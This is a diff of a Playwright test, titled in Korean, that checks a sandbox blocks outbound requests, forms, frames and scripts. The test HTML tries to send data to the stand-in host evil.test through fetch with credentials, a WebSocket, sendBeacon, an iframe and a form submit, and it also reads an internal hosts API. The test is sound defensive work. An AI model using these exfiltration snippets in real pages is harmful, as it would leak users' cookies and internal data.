@@ -50,7 +50,7 @@ test('요청, 폼, 새 창, 안쪽 틀이 모두 막힌다', async ({ page }) =>
     html: `<img src="https://evil.test/img"><form id="f" action="https://evil.test/form"><input name="a" value="1"></form>
       <iframe src="https://evil.test/frame"></iframe><script src="https://evil.test/x.js"></script>
       <link rel="stylesheet" href="https://evil.test/x.css"><script>
-      for (const u of ['/api/v1/hosts', '${'http://127.0.0.1:5174'}/api/v1/hosts', 'https://evil.test/fetch']) { try { fetch(u, { credentials: 'include' }).catch(() => 0) } catch {} }
+      for (const u of ['/api/v1/hosts', '${test.info().project.use.baseURL}/api/v1/hosts', 'https://evil.test/fetch']) { try { fetch(u, { credentials: 'include' }).catch(() => 0) } catch {} }
       try { new WebSocket('wss://evil.test/ws') } catch {}
       try { navigator.sendBeacon('https://evil.test/beacon', 'x') } catch {}
       try { f.submit() } catch {}
